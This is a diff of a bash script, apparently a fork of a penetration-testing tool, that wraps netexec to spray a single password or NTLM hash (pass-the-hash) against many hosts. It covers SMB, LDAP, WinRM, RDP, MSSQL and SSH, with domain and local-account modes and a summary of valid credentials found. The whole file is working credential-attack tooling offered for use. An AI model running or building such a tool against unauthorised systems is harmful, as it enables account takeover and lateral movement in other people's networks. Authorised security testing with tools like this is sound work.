@@ -1,15 +1,98 @@
 #!/bin/bash
-
+#
+# nxcspray - spray known credentials against multiple services with netexec
+#
+# Original tool by NTHSec: https://github.com/NTHSec/nxcspray
+# All credit for the original idea and script structure goes to NTHSec.
+# Fork additions: --local-auth, --both-auth, NTLM hash (pass-the-hash),
+#   -d <domain>, --nxc-args passthrough, --stop-on-success, colored output,
+#   progress counters and an end-of-run hit summary.
+#
+# Requires netexec (nxc) in PATH - https://www.netexec.wiki/
+#
+# Exit code: 0 if at least one valid credential was found, 1 otherwise.
+#
 # Usage:
-#   nxcspray <protocols|all> <targets> -u <username> -p <password>
+#   nxcspray <protocols|all> <targets> -u <username> [-p <password> | -H <hash>] [options]
 #
 # Examples:
 #   nxcspray all 10.10.10.10 -u bob -p password
-#   nxcspray smb,ldap,winrm hosts.txt -u bob -p password
+#   nxcspray smb,winrm hosts.txt -u administrator -H <ntlm-hash> --both-auth
+
+usage() {
+    cat <<'EOF'
+nxcspray - credential spraying wrapper around netexec (nxc)
+Fork of NTHSec/nxcspray (https://github.com/NTHSec/nxcspray) - original credit: NTHSec
+
+Usage:
+  nxcspray <protocols|all> <targets> -u <username> [-p <password> | -H <hash>] [options]
+
+Positional arguments:
+  protocols    comma-separated protocols: smb,ldap,winrm,rdp,mssql,ssh (or 'all')
+  targets      IP, hostname, CIDR, comma-separated list or a file with one target per line
+
+Credentials (exactly one of -p / -H is required):
+  -u, --username <name>    username (comma-separated lists and files also work,
+                           netexec handles those natively)
+  -p, --password <pass>    plaintext password
+  -H, --hash <hash>        NTLM hash - pass-the-hash (LM:NTLM or plain NTLM)
+                           (smb, ldap, winrm, rdp, mssql only - ssh is skipped)
+
+Options:
+  -d, --domain <domain>    domain to authenticate to (not used for local auth / ssh)
+      --local-auth         authenticate against each target's local SAM
+                           (smb, winrm, rdp, mssql only - ldap/ssh are skipped)
+      --both-auth          try BOTH domain auth and local auth on every target
+      --nxc-args "<args>"  extra netexec flags passed verbatim, e.g.
+                           --nxc-args "--aesKey <key> --kdcHost <dc> --ufail-limit 3"
+      --stop-on-success    stop the whole spray after the first valid credential
+  -h, --help               show this help
+
+Output:
+  Attempts are labelled [i/N] and per hit a summary line is collected.
+  At the end (or on Ctrl-C) a hit summary is printed.
+  Exit code 0 = at least one valid credential found, 1 = none.
+  Colors are disabled automatically when output is piped/redirected
+  or when the NO_COLOR environment variable is set (https://no-color.org).
+
+Examples:
+  nxcspray all 10.10.10.10 -u bob -p 'Il0vemyj0b2025!'
+  nxcspray smb,winrm hosts.txt -u e.hills -p 'Passw0rd!' --both-auth
+  nxcspray smb 10.10.10.0/24 -u administrator -H <ntlm-hash> --local-auth
+  nxcspray all hosts.txt -u bob -p 'Passw0rd!' -d corp.local --stop-on-success
+
+EOF
+}
+
+# ---- Colors (auto-disabled when piped/redirected or NO_COLOR is set) ----
+if [ -t 1 ] && [ -z "${NO_COLOR:-}" ]; then
+    C_RST=$'\033[0m'; C_B=$'\033[1m'
+    C_G=$'\033[32m';  C_Y=$'\033[33m'; C_RED=$'\033[91m'; C_CY=$'\033[36m'
+    export FORCE_COLOR=1        # keep netexec's own colors alive through the tee pipe
+else
+    C_RST=""; C_B=""; C_G=""; C_Y=""; C_RED=""; C_CY=""
+    export NO_COLOR=1           # keep netexec's colors out of piped output/logs
+fi
+export PYTHONUNBUFFERED=1       # keep netexec output live when piped through tee
+
+msg_info() { printf '%s\n' "${C_CY}[*]${C_RST} $*"; }
+msg_ok()   { printf '%s\n' "${C_G}[+]${C_RST} $*"; }
+msg_warn() { printf '%s\n' "${C_Y}[!]${C_RST} $*"; }
+msg_err()  { printf '%s\n' "${C_RED}[-]${C_RST} $*"; }
 
 # ---- Argument Validation ----
+if [ "$#" -eq 0 ]; then
+    usage
+    exit 1
+fi
+
+if [ "$1" = "-h" ] || [ "$1" = "--help" ]; then
+    usage
+    exit 0
+fi
+
 if [ "$#" -lt 4 ]; then
-    echo "[-] Usage: $0 <protocols|all> <targets> -u <username> -p <password>"
+    usage
     exit 1
 fi
 
@@ -18,21 +101,59 @@ TARGETS_RAW="$2"
 shift 2
 
 USER=""
+USER_SET=0
 PASS=""
+PASS_SET=0
+HASH=""
+HASH_SET=0
+DOMAIN=""
+LOCAL_AUTH=0
+BOTH_AUTH=0
+STOP_ON_SUCCESS=0
+NXC_EXTRA=""
 
-while getopts "u:p:" opt; do
-    case $opt in
-        u) USER="$OPTARG" ;;
-        p) PASS="$OPTARG" ;;
-        *)
-            echo "[-] Invalid flag"
-            exit 1
-            ;;
+while [ $# -gt 0 ]; do
+    case "$1" in
+        -u|--username)
+            [ $# -ge 2 ] || { msg_err "$1 needs a value"; exit 1; }
+            USER="$2"; USER_SET=1; shift 2 ;;
+        -p|--password)
+            [ $# -ge 2 ] || { msg_err "$1 needs a value"; exit 1; }
+            PASS="$2"; PASS_SET=1; shift 2 ;;
+        -H|--hash)
+            [ $# -ge 2 ] || { msg_err "$1 needs a value"; exit 1; }
+            HASH="$2"; HASH_SET=1; shift 2 ;;
+        -d|--domain)
+            [ $# -ge 2 ] || { msg_err "$1 needs a value"; exit 1; }
+            DOMAIN="$2"; shift 2 ;;
+        --nxc-args)
+            [ $# -ge 2 ] || { msg_err "$1 needs a value"; exit 1; }
+            NXC_EXTRA="$2"; shift 2 ;;
+        --local-auth)      LOCAL_AUTH=1; shift ;;
+        --both-auth)       BOTH_AUTH=1; shift ;;
+        --stop-on-success) STOP_ON_SUCCESS=1; shift ;;
+        -h|--help)         usage; exit 0 ;;
+        *)                 msg_err "Unknown option: $1"; echo; usage; exit 1 ;;
     esac
 done
 
-if [ -z "$USER" ] || [ -z "$PASS" ]; then
-    echo "[-] Missing required flags: -u <username> -p <password>"
+if [ "$USER_SET" -eq 0 ]; then
+    msg_err "Missing required flag: -u <username>"
+    exit 1
+fi
+
+if [ "$PASS_SET" -eq 0 ] && [ "$HASH_SET" -eq 0 ]; then
+    msg_err "Missing credentials: provide -p <password> or -H <ntlm-hash>"
+    exit 1
+fi
+
+if [ "$PASS_SET" -eq 1 ] && [ "$HASH_SET" -eq 1 ]; then
+    msg_err "Use -p (password) OR -H (hash), not both"
+    exit 1
+fi
+
+if ! command -v nxc >/dev/null 2>&1; then
+    msg_err "netexec (nxc) not found in PATH - install it first: https://www.netexec.wiki/"
     exit 1
 fi
 
@@ -43,19 +164,209 @@ else
     IFS=',' read -ra PROTO_ARRAY <<< "$PROTOS_RAW"
 fi
 
+for PROTO in "${PROTO_ARRAY[@]}"; do
+    case "$PROTO" in
+        smb|ldap|winrm|rdp|mssql|ssh) ;;
+        *) msg_err "Unknown protocol: '$PROTO' (valid: smb, ldap, winrm, rdp, mssql, ssh, all)"; exit 1 ;;
+    esac
+done
+
+# de-duplicate while preserving order
+UNIQ_PROTOS=(); SEEN=","
+for PROTO in "${PROTO_ARRAY[@]}"; do
+    case "$SEEN" in
+        *",$PROTO,"*) : ;;
+        *) UNIQ_PROTOS+=("$PROTO"); SEEN="${SEEN}${PROTO}," ;;
+    esac
+done
+PROTO_ARRAY=("${UNIQ_PROTOS[@]}")
+
 # ---- Target Handling ----
 if [ -f "$TARGETS_RAW" ]; then
-    TARGETS=$(cat "$TARGETS_RAW")
+    if [ ! -r "$TARGETS_RAW" ]; then
+        msg_err "Cannot read targets file: $TARGETS_RAW"
+        exit 1
+    fi
+    RAW_TARGETS=$(tr -d '\r' < "$TARGETS_RAW")
+    msg_info "Targets: $TARGETS_RAW ($(grep -c . "$TARGETS_RAW") entries)"
 else
-    TARGETS="$TARGETS_RAW"
+    RAW_TARGETS="$TARGETS_RAW"
+    msg_info "Targets: $TARGETS_RAW"
 fi
+
+TARGET_ARR=()
+while IFS= read -r _line; do
+    read -ra _words <<< "$_line"
+    TARGET_ARR+=("${_words[@]}")
+done < <(printf '%s\n' "$RAW_TARGETS" | tr ',' ' ')
+
+CLEAN_TARGETS=()
+for TARGET in "${TARGET_ARR[@]}"; do
+    [ -n "$TARGET" ] && CLEAN_TARGETS+=("$TARGET")
+done
+
+if [ "${#CLEAN_TARGETS[@]}" -eq 0 ]; then
+    msg_err "No valid targets found"
+    exit 1
+fi
+TARGET_ARR=("${CLEAN_TARGETS[@]}")
+
+# ---- Auth Mode Handling ----
+if [ "$BOTH_AUTH" -eq 1 ]; then
+    AUTH_MODES=("domain" "local")
+elif [ "$LOCAL_AUTH" -eq 1 ]; then
+    AUTH_MODES=("local")
+else
+    AUTH_MODES=("domain")
+fi
+
+# netexec feature support per protocol (per netexec's proto_args):
+#   --local-auth : smb, winrm, rdp, mssql
+#   -H <hash>    : smb, ldap, winrm, rdp, mssql
+#   -d <domain>  : smb, ldap, winrm, rdp, mssql (not ssh)
+proto_supports_local()  { case "$1" in smb|winrm|rdp|mssql) return 0 ;; *) return 1 ;; esac; }
+proto_supports_hash()   { case "$1" in smb|ldap|winrm|rdp|mssql) return 0 ;; *) return 1 ;; esac; }
+proto_supports_domain() { case "$1" in smb|ldap|winrm|rdp|mssql) return 0 ;; *) return 1 ;; esac; }
+
+if [ "$HASH_SET" -eq 1 ]; then
+    CRED_TYPE="NTLM hash (pass-the-hash)"
+else
+    CRED_TYPE="password"
+fi
+
+echo
+msg_info "nxcspray - fork of NTHSec/nxcspray (original credit: NTHSec)"
+msg_info "Credential type: $CRED_TYPE"
+msg_info "Auth modes: ${AUTH_MODES[*]}"
+[ -n "$DOMAIN" ] && msg_info "Domain: $DOMAIN"
+[ -n "$NXC_EXTRA" ] && msg_info "Extra netexec args: $NXC_EXTRA"
+
+# ---- Hit Tracking / Summary ----
+ATTEMPTS=0
+HITS=0
+HIT_PROTO=(); HIT_TARGET=(); HIT_USER=(); HIT_MODE=()
+
+print_summary() {
+    printf '\n%s\n' "${C_B}================ nxcspray summary ================${C_RST}"
+    printf '  attempts : %s\n' "$ATTEMPTS"
+    printf '  hits      : %s%s%s\n' "$C_G" "$HITS" "$C_RST"
+    local i
+    for i in "${!HIT_PROTO[@]}"; do
+        printf '  %s%-6s%s %-20s %-15s (%s auth)\n' \
+            "$C_G" "${HIT_PROTO[$i]}" "$C_RST" "${HIT_TARGET[$i]}" "${HIT_USER[$i]}" "${HIT_MODE[$i]}"
+    done
+    printf '%s\n' "${C_B}===================================================${C_RST}"
+}
+
+on_interrupt() {
+    msg_warn "Interrupted - partial results:"
+    print_summary
+    exit 130
+}
+trap on_interrupt INT
+
+TMPFILE=$(mktemp /tmp/nxcspray.XXXXXX)
+trap 'rm -f "$TMPFILE"' EXIT
+
+# ---- Spray Helper ----
+run_nxc() {
+    local proto="$1" target="$2" mode="$3" idx="$4" total="$5"
+    local label="$mode auth"
+    local args=("$proto" "$target" "--username=$USER")
+
+    if [ "$PASS_SET" -eq 1 ]; then
+        args+=("--password=$PASS")
+    elif [ "$HASH_SET" -eq 1 ]; then
+        args+=("--hash=$HASH")
+    fi
+
+    case "$mode" in
+        domain)
+            if [ -n "$DOMAIN" ] && proto_supports_domain "$proto"; then
+                args+=(-d "$DOMAIN")
+            fi
+            ;;
+        local)
+            args+=(--local-auth)
+            ;;
+    esac
+
+    if [ -n "$NXC_EXTRA" ]; then
+        # split on whitespace and append verbatim
+        read -ra EXTRA_ARR <<< "$NXC_EXTRA"
+        args+=("${EXTRA_ARR[@]}")
+    fi
+
+    printf '%s\n' "${C_B}    -> [$idx/$total] $target [$label]${C_RST}"
+
+    ATTEMPTS=$((ATTEMPTS + 1))
+
+    nxc "${args[@]}" 2>&1 | tee "$TMPFILE"
+    local rc=${PIPESTATUS[0]}
+    if [ "$rc" -eq 2 ]; then
+        msg_warn "netexec rejected this argument combination (exit code 2) - check your flags/--nxc-args"
+    fi
+
+    local hit
+    hit=$(grep -m1 '\[+\]' "$TMPFILE" || true)
+
+    if [ -n "$hit" ]; then
+        HITS=$((HITS + 1))
+        HIT_PROTO+=("$proto")
+        HIT_TARGET+=("$target")
+        HIT_USER+=("$USER")
+        HIT_MODE+=("$mode")
+        msg_ok "HIT on $target via $proto ($label)"
+    fi
+
+    if [ "$STOP_ON_SUCCESS" -eq 1 ] && [ -n "$hit" ]; then
+        msg_warn "Stopping on first success"
+        print_summary
+        exit 0
+    fi
+}
 
 # ---- Spray Loop ----
 for PROTO in "${PROTO_ARRAY[@]}"; do
-    echo "[+] Spraying protocol: $PROTO"
+    # skip protocols that cannot authenticate with a hash at all
+    if [ "$HASH_SET" -eq 1 ] && ! proto_supports_hash "$PROTO"; then
+        msg_err "$PROTO: NTLM hash auth not supported - skipping $PROTO"
+        continue
+    fi
 
-    for TARGET in $TARGETS; do
-        echo "    -> Target: $TARGET"
-        nxc "$PROTO" "$TARGET" -u "$USER" -p "$PASS"
+    # -d has no meaning for ssh
+    if [ -n "$DOMAIN" ] && ! proto_supports_domain "$PROTO"; then
+        msg_err "$PROTO: -d <domain> not supported, authenticating without domain"
+    fi
+
+    # keep only the auth modes this protocol supports
+    MODES_HERE=()
+    for MODE in "${AUTH_MODES[@]}"; do
+        if [ "$MODE" = "local" ] && ! proto_supports_local "$PROTO"; then
+            msg_err "$PROTO: --local-auth not supported - skipping local attempts"
+            continue
+        fi
+        MODES_HERE+=("$MODE")
+    done
+    [ "${#MODES_HERE[@]}" -gt 0 ] || continue
+
+    NTARGETS=${#TARGET_ARR[@]}
+    NMODES=${#MODES_HERE[@]}
+    msg_ok "Spraying protocol: $PROTO ($NTARGETS target(s) x $NMODES mode(s) = $((NTARGETS * NMODES)) attempt(s))"
+
+    TIDX=0
+    for TARGET in "${TARGET_ARR[@]}"; do
+        TIDX=$((TIDX + 1))
+        for MODE in "${MODES_HERE[@]}"; do
+            run_nxc "$PROTO" "$TARGET" "$MODE" "$TIDX" "$NTARGETS"
+        done
     done
 done
+
+print_summary
+
+if [ "$HITS" -gt 0 ]; then
+    exit 0
+else
+    exit 1
+fi
